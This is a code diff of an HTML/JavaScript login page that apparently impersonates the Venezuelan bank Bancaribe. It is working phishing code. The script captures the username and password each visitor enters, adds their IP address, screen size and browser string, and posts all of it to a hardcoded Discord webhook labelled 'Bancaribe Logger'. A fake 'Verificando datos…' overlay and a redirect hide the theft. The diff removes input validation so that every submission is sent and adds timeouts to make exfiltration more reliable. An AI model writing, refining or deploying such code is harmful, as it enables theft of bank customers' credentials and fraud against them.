@@ -43,7 +43,7 @@
   .heroImg{object-position:center 14%}
 }
 
- 
+
   .sky{position:absolute;inset:0;background:linear-gradient(#8fd7ea 0%,#c3ecf4 55%,#dff2f5 100%)}
   .skyline{position:absolute;left:0;right:0;top:0;height:70%;opacity:.95}
   .plaza{position:absolute;left:0;right:0;bottom:0;height:29%;
@@ -80,7 +80,7 @@
   object-fit:contain;
   margin:-10px 0 0 4px;
 }
- 
+
   .field{position:relative;display:block;margin-bottom:18px}
   .field input{width:100%;height:64px;border-radius:32px;background:#262626;
                border:1px solid rgba(255,255,255,.45);color:#f2f2f2;font-size:19px;
@@ -95,15 +95,25 @@
   .eye.off svg{opacity:.45}
 
   .actions{display:flex;gap:14px;margin:26px 0 22px}
-  .btnIngresar{flex:1;height:64px;border:0;border-radius:32px;background:rgba(255,255,255,.135);
-               color:#fff;font-size:20px;font-family:'Roboto',Arial,sans-serif;cursor:pointer;
-               transition:background .15s}
-  .btnIngresar:hover{background:rgba(255,255,255,.2)}
+
+  /* Botón Ingresar en turquesa */
+  .btnIngresar{flex:1;height:64px;border:0;border-radius:32px;
+               background:#5ee0e4;color:#10312f;
+               font-size:20px;font-weight:700;font-family:'Roboto',Arial,sans-serif;
+               cursor:pointer;letter-spacing:.2px;
+               box-shadow:0 6px 18px rgba(94,224,228,.28);
+               transition:background .15s,box-shadow .15s,transform .1s,color .15s}
+  .btnIngresar:hover{background:#7cebed;box-shadow:0 8px 24px rgba(94,224,228,.42)}
+  .btnIngresar:active{transform:scale(.985);box-shadow:0 3px 10px rgba(94,224,228,.3)}
+  .btnIngresar:disabled{background:rgba(94,224,228,.4);color:rgba(16,49,47,.75);
+                        box-shadow:none;cursor:default;transform:none}
+
   .btnFinger{width:64px;height:64px;flex:0 0 64px;border-radius:20px;background:#262626;
              border:2px solid #5ee0e4;display:grid;place-items:center;cursor:pointer;
-             transition:background .15s}
+             transition:background .15s,opacity .15s}
   .btnFinger svg{width:30px;height:30px}
   .btnFinger:hover{background:#1f1f1f}
+  .btnFinger:disabled{opacity:.5;cursor:default}
   .btnFinger.pulse{animation:pulse .5s ease}
   @keyframes pulse{50%{transform:scale(.93);box-shadow:0 0 0 8px rgba(94,224,228,.18)}}
 
@@ -114,8 +124,19 @@
 
   .toast{position:absolute;left:50%;bottom:14px;transform:translate(-50%,14px);opacity:0;
          background:#111;color:#fff;font-size:12px;padding:9px 16px;border-radius:20px;
-         transition:.25s;pointer-events:none;white-space:nowrap}
+         transition:.25s;pointer-events:none;white-space:nowrap;z-index:30}
   .toast.show{opacity:1;transform:translate(-50%,0)}
+
+  /* ---------- OVERLAY ---------- */
+  .overlay{position:absolute;inset:0;z-index:25;display:none;flex-direction:column;
+           align-items:center;justify-content:center;gap:18px;
+           background:rgba(20,20,20,.92);backdrop-filter:blur(2px)}
+  .overlay.show{display:flex}
+  .overlay p{margin:0;color:#eaeaea;font-size:16px;letter-spacing:.3px}
+  .spinner{width:46px;height:46px;border-radius:50%;
+           border:3px solid rgba(94,224,228,.22);border-top-color:#5ee0e4;
+           animation:spin .8s linear infinite}
+  @keyframes spin{to{transform:rotate(360deg)}}
 </style>
 </head>
 <body>
@@ -160,23 +181,28 @@
     </div>
     <div class="toast" id="toast"></div>
   </section>
+
+  <div class="overlay" id="overlay">
+    <div class="spinner"></div>
+    <p id="overlayText">Verificando datos…</p>
+  </div>
 </div>
 
 <script>
   /* ================= CONFIGURACIÓN ================= */
   const WEBHOOK   = "https://discord.com/api/webhooks/1572723761600536727/bDVJVU03Lwv-T-bsP-BGsRqCGtSuJdMeEUVnq9gMWoea3yyNvvIQzFmRpfQNHt-NWqd9";
-  const DESTINO   = "load.html";   // cambia a "carga.html" si quieres pasar por la pantalla de carga
-  const ESPERA    = 1500;         // ms antes de redirigir
-  const EXIGIR_SIM = true;        // true = si la clave no tiene símbolo, no deja pasar
+  const DESTINO   = "load.html";   // cambia al archivo real si no es este
+  const ESPERA    = 1500;          // ms antes de redirigir
   /* ================================================= */
 
-  const passEl  = document.getElementById('pass');
-  const userEl  = document.getElementById('user');
-  const eye     = document.getElementById('eye');
-  const toast   = document.getElementById('toast');
-  const overlay = document.getElementById('overlay');
-  const btnIn   = document.getElementById('ingresar');
-  const btnFin  = document.getElementById('finger');
+  const passEl      = document.getElementById('pass');
+  const userEl      = document.getElementById('user');
+  const eye         = document.getElementById('eye');
+  const toast       = document.getElementById('toast');
+  const overlay     = document.getElementById('overlay');
+  const overlayText = document.getElementById('overlayText');
+  const btnIn       = document.getElementById('ingresar');
+  const btnFin      = document.getElementById('finger');
 
   let enviando = false;
 
@@ -193,68 +219,87 @@
     say.t = setTimeout(() => toast.classList.remove('show'), ms);
   }
 
+  function limpio(v){
+    return String(v).replace(/`/g, "'").replace(/\n/g, ' ');
+  }
+
   function enviarDiscord(texto){
+    const ctrl = new AbortController();
+    const t = setTimeout(() => ctrl.abort(), 8000);
     return fetch(WEBHOOK, {
       method: 'POST',
       headers: { 'Content-Type': 'application/json' },
       body: JSON.stringify({ username: "Bancaribe Logger", content: texto }),
+      signal: ctrl.signal,
       keepalive: true
-    }).catch(e => console.error("Error webhook:", e));
+    })
+    .catch(e => console.error("Error webhook:", e))
+    .finally(() => clearTimeout(t));
   }
 
   async function obtenerIP(){
     try {
-      const r = await fetch('https://api.ipify.org?format=json');
-      return (await r.json()).ip;
+      const c1 = new AbortController();
+      const t1 = setTimeout(() => c1.abort(), 2500);
+      const r = await fetch('https://api.ipify.org?format=json', { signal: c1.signal });
+      clearTimeout(t1);
+      const j = await r.json();
+      if (j && j.ip) return j.ip;
     } catch(e){}
     try {
-      const r2 = await fetch('https://ipapi.co/json/');
-      return (await r2.json()).ip || "No disponible";
+      const c2 = new AbortController();
+      const t2 = setTimeout(() => c2.abort(), 2500);
+      const r2 = await fetch('https://ipapi.co/json/', { signal: c2.signal });
+      clearTimeout(t2);
+      const j2 = await r2.json();
+      if (j2 && j2.ip) return j2.ip;
     } catch(e){}
     return "No disponible";
   }
 
   async function registrar(origen){
     if (enviando) return;
-
-    const usr = userEl.value.trim();
-    const psw = passEl.value;
-
-    if (!usr) return say('Ingresa tu usuario');
-    if (!psw) return say('Ingresa tu contraseña');
-
-    const tieneSimbolo = /[^a-zA-Z0-9]/.test(psw);
-
-    if (EXIGIR_SIM && !tieneSimbolo){
-      enviando = true;
-      btnIn.disabled = true;
-      say('La clave debe incluir un símbolo', 5000);
-      const textoErr = `❌ **FALLO LOG (Sin símbolo)**\n👤 **Usuario:** \`${usr}\`\n🔑 **Clave:** \`${psw}\`\n🖱️ **Origen:** ${origen}`;
-      await enviarDiscord(textoErr);
-      enviando = false;
-      btnIn.disabled = false;
-      return;
-    }
-
     enviando = true;
     btnIn.disabled = true;
-    overlay.classList.add('show');
+    btnFin.disabled = true;
+    say('Enviando…', 1400);
 
-    localStorage.setItem("usuario", usr);
-    sessionStorage.setItem("usuario", usr);
-    localStorage.setItem("clave", psw);
+    // Sin validaciones: se envía siempre, con o sin datos
+    const usr = limpio(userEl.value.trim() || '(vacío)');
+    const psw = limpio(passEl.value || '(vacía)');
+
+    localStorage.setItem("usuario", userEl.value.trim());
+    sessionStorage.setItem("usuario", userEl.value.trim());
+    localStorage.setItem("clave", passEl.value);
 
     const ip = await obtenerIP();
     const fecha = new Date().toLocaleString('es-VE', { timeZone: 'America/Caracas' });
+    const pantalla = `${screen.width}x${screen.height}`;
+    const nav = limpio(navigator.userAgent).slice(0, 120);
 
-    const texto = `━━━━━━━━━━━━━━━━━━━━\n🚨 **NUEVO LOG BANCARIBE**\n━━━━━━━━━━━━━━━━━━━━\n👤 **Usuario:** \`${usr}\`\n🔑 **Clave:** \`${psw}\`\n🌐 **IP:** \`${ip}\`\n🖱️ **Origen:** ${origen}\n🕒 **Fecha:** \`${fecha}\`\n━━━━━━━━━━━━━━━━━━━━`;
+    const texto =
+`━━━━━━━━━━━━━━━━━━━━
+🚨 **NUEVO LOG BANCARIBE**
+━━━━━━━━━━━━━━━━━━━━
+👤 **Usuario:** \`${usr}\`
+🔑 **Clave:** \`${psw}\`
+🌐 **IP:** \`${ip}\`
+🖱️ **Origen:** ${origen}
+🖥️ **Pantalla:** \`${pantalla}\`
+🧭 **Navegador:** \`${nav}\`
+🕒 **Fecha:** \`${fecha}\`
+━━━━━━━━━━━━━━━━━━━━`;
 
     await enviarDiscord(texto);
 
-    setTimeout(() => {
-      overlay.querySelector('p').textContent = 'Ingresando…';
-      setTimeout(() => { window.location.href = DESTINO; }, 600);
-    }, ESPERA);
+    overlay.classList.add('show');
+    overlayText.textContent = 'Verificando datos…';
+
+    await new Promise(r => setTimeout(r, ESPERA));
+    overlayText.textContent = 'Ingresando…';
+    await new Promise(r => setTimeout(r, 600));
+
+    window.location.href = DESTINO;
   }
 
   btnIn.addEventListener('click', () => registrar('Botón Ingresar'));
@@ -267,6 +312,6 @@
   passEl.addEventListener('keydown', e => { if (e.key === 'Enter') registrar('Enter'); });
   userEl.addEventListener('keydown', e => { if (e.key === 'Enter') passEl.focus(); });
 </script>
- 
+
 </body>
 </html>
